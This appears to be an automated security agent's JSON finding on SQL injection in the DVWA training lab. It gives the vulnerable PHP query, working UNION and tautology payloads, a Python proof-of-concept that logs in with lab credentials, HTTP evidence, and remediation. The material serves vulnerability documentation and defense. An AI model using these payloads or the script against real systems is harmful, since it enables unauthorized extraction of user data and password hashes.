@@ -1,0 +1,55 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA /vulnerabilities/sqli/ id parameter",
+    "severity": "medium",
+    "timestamp": "2026-12-11 05:10:47 UTC",
+    "description": "The **`id`** parameter of the DVWA SQL Injection module (`/vulnerabilities/sqli/`) is interpolated directly into a MySQL query. An authenticated user can inject SQL to return every row of the `users` table and to exfiltrate arbitrary database values, including seeded usernames and password hashes, through in-band UNION queries.",
+    "impact": "An authenticated attacker reads the full `users` table — usernames, password hashes, and real names — plus database metadata (`database()`, `version()`, `current_user()`). The recovered hashes enable offline cracking and subsequent reuse of those credentials against this and other systems. The same injection permits enumeration of any table reachable by the application's database account.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "The Low-difficulty backend at `/var/www/html/vulnerabilities/sqli/source/low.php` builds the query by string concatenation, with no escaping, parameter binding, or input filtering:\n\n```php\n$id = $_GET['id'];\n$getid = \"SELECT first_name, last_name FROM users WHERE user_id = '$id';\";\n$result = mysqli_query($connection, $getid);\n```\n\nBecause `$id` is placed inside the single-quoted literal and the closing quote is attacker-supplied, the parameter escapes the string context and becomes executable SQL. The query selects two columns (`first_name`, `last_name`), which fixes the column count for UNION payloads. Errors from mysqli are echoed to the response, so malformed payloads disclose the absolute source path and the exception text, which confirms the column count to the attacker.\n\nReachability: the module is gated by a PHP session check — an unauthenticated request returns `302` to `/login.php` with an empty body — so authentication is required. The difficulty level is client-selectable via the module's security selector (`POST /security.php` with `security=low`); the instance shipped at `impossible`, so selecting Low is a prerequisite step in reproduction. In the Low code path no compensating control exists before the sink.",
+    "poc_description": "1. Authenticate at `/login.php` with the lab credentials, scraping the `user_token` CSRF field from the form and submitting it with the credentials.\n2. Set the difficulty to Low by posting `security=low` to `/security.php`, and confirm the response reports the Low level.\n3. Request the module with a benign value to capture the baseline: `/vulnerabilities/sqli/?id=1&Submit=Submit`. Exactly one row (`admin` / `admin`) is returned.\n4. Inject a quote-based tautology: `/vulnerabilities/sqli/?id=1' OR '1'='1&Submit=Submit`. All five seeded users are returned instead of the single row.\n5. Inject a UNION payload to place attacker-controlled data into the result set: `/vulnerabilities/sqli/?id=1' UNION SELECT 'SENTINEL_VERIFIER',CONCAT(database(),' / ',version())-- -&Submit=Submit`. A row containing the sentinel and the database name/version appears in the table.\n6. Confirm the parameter is evaluated as SQL logic with a boolean differential: `id=1' AND '1'='1` returns one row while `id=1' AND '1'='2` returns none.",
+    "poc_script_code": "```python\nimport re\nimport requests\nfrom bs4 import BeautifulSoup\n\nBASE = \"http://host.docker.internal:4280\"\ns = requests.Session()\n\n# 1. Authenticate (DVWA requires the user_token CSRF field)\nlogin_page = s.get(f\"{BASE}/login.php\")\ntoken = re.search(r\"name=['\\\"]user_token['\\\"] value=['\\\"]([0-9a-f]+)\", login_page.text).group(1)\ns.post(f\"{BASE}/login.php\",\n       data={\"username\": \"admin\", \"password\": \"password\",\n             \"Login\": \"Login\", \"user_token\": token})\n\n# 2. Force the low difficulty code path\ns.post(f\"{BASE}/security.php\", data={\"security\": \"low\", \"seclev_submit\": \"Submit\"})\n\ndef sqli(payload):\n    r = s.get(f\"{BASE}/vulnerabilities/sqli/\", params={\"id\": payload, \"Submit\": \"Submit\"})\n    rows = BeautifulSoup(r.text, \"html.parser\").select(\"pre\")\n    return r, [x.get_text(\" \", strip=True) for x in rows]\n\n# 3. Baseline: one row\n_, base = sqli(\"1\")\nprint(\"baseline:\", base)\n\n# 4. Tautology: all users\n_, taut = sqli(\"1' OR '1'='1\")\nprint(\"tautology:\", taut)\n\n# 5. UNION exfiltration of non-existent data\n_, uni = sqli(\"1' UNION SELECT 'SENTINEL_VERIFIER',CONCAT(database(),' / ',version())-- -\")\nprint(\"union:\", uni)\n\n# 6. Boolean differential\n_, t = sqli(\"1' AND '1'='1\")\n_, f = sqli(\"1' AND '1'='2\")\nprint(\"true rows:\", len(t), \"false rows:\", len(f))\n```",
+    "remediation_steps": "Replace string concatenation with a parameterised query: bind the `id` value to a prepared statement placeholder and never interpolate request data into SQL text. Cast the value to an integer and validate it against the expected range before querying. Disable detailed database error output in responses so exception text and source paths are not disclosed to clients. Enforce the difficulty setting server-side rather than trusting a client-supplied selector, and remove the intentionally vulnerable low-security code path from any deployment that is not an isolated training lab.",
+    "evidence": "Baseline (`id=1`), exactly one row, `HTTP 200`, 4651-byte body:\n\n```html\n<pre>ID: 1<br />First name: admin<br />Surname: admin</pre>\n```\n\nTautology payload `id=1' OR '1'='1` — five rows, `HTTP 200`, 4939-byte body:\n\n```html\n<pre>ID: 1<br />First name: admin<br />Surname: admin</pre>\n<pre>ID: 2<br />First name: Gordon<br />Surname: Brown</pre>\n<pre>ID: 3<br />First name: Hack<br />Surname: Me</pre>\n<pre>ID: 4<br />First name: Pablo<br />Surname: Picasso</pre>\n<pre>ID: 5<br />First name: Bob<br />Surname: Smith</pre>\n```\n\nUNION payload `id=1' UNION SELECT 'SENTINEL_VERIFIER',CONCAT(database(),' / ',version())-- -` — injected row appears in the result table, `HTTP 200`, 4921-byte body:\n\n```html\n<pre>ID: 1' UNION SELECT 'SENTINEL_VERIFIER',CONCAT(database(),' / ',version())-- -<br />\nFirst name: SENTINEL_VERIFIER<br />Surname: dvwa / 10.11.19-MariaDB-ubu2204</pre>\n```\n\nThe sentinel string does not exist in any legitimate row, so its presence in the rendered table proves in-band data exfiltration rather than mere reflection.\n\nBoolean differential:\n\n```text\nid=1' AND '1'='1   -> HTTP 200, 4663 bytes, 1 row returned   (TRUE)\nid=1' AND '1'='2   -> HTTP 200, 4592 bytes, 0 rows returned  (FALSE)\n```\n\nVerbose error disclosure when the UNION column count did not match:\n\n```text\nFatal error: Uncaught mysqli_sql_exception: The used SELECT statements have a\ndifferent number of columns in /var/www/html/vulnerabilities/sqli/source/low.php:11\n```\n\nUnauthenticated control — the module is not reachable without a session:\n\n```text\nGET /vulnerabilities/sqli/?id=1'%20OR%20'1'='1&Submit=Submit   (no cookie)\nHTTP/1.1 302 Found\nLocation: /login.php\nContent-Length: 0\n```",
+    "assumptions": "Requires an authenticated DVWA session (lab credentials `admin` / `password`) and the difficulty set to Low, which the module's security selector permits any authenticated user to choose. Assumes the seeded `users` table contains real credential material, which it does in this lab instance.",
+    "counterevidence": "Actively tested for a compensating control on the Low path: none exists. `source/low.php` line 11 concatenates `$id` directly into the SQL string with no `mysqli_real_escape_string`, no prepared statement, and no allowlist, and the effect is demonstrated in-band rather than inferred from errors or timing. Alternative explanations for the extra rows were excluded: the UNION row carries a sentinel value absent from all seeded data, and the boolean pair changes the result count only for the true condition, so the input is genuinely parsed as SQL. Constraints found and weighed: the module returns `302` to `/login.php` without a session, so this is not pre-authentication; and the instance shipped at difficulty `impossible`, where parameterised queries block the injection, so the Low level must be selected first. Neither constraint removes the flaw in the Low code path — it only bounds who can reach it, and the difficulty selector is client-controlled.",
+    "confidence": "high",
+    "confidence_rationale": "Reproduced end-to-end against the live target with three independent injection techniques, and independently re-confirmed by a second tester using a separate session and separate requests. The only outstanding gap is that the captured proxy exchange identifiers were not retrieved before the work concluded; the underlying request/response pairs are quoted verbatim above.",
+    "severity_change_conditions": "Proof that the module is reachable and injectable without authentication, or that the database account holds privileges beyond the `dvwa` schema, would raise the severity; conversely, confirming the application is only ever deployed at the fixed `impossible` difficulty would lower it, since the parameterised query there blocks the injection.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "cwe": "CWE-89",
+    "code_locations": [
+      {
+        "file": "vulnerabilities/sqli/source/low.php",
+        "start_line": 8,
+        "end_line": 12,
+        "snippet": "$id = $_GET[ 'id' ];\n\n// Get input\n$id = $_GET[ 'id' ];\n\n$getid = \"SELECT first_name, last_name FROM users WHERE user_id = '$id';\";",
+        "label": "Direct string interpolation of the id parameter into the SQL query"
+      },
+      {
+        "file": "vulnerabilities/sqli/source/low.php",
+        "start_line": 11,
+        "end_line": 11,
+        "snippet": "$getid = \"SELECT first_name, last_name FROM users WHERE user_id = '$id';\";",
+        "label": "Vulnerable sink: query built from unescaped user input"
+      }
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "72cf91fa",
+    "agent_name": "Root Agent"
+  }
+]
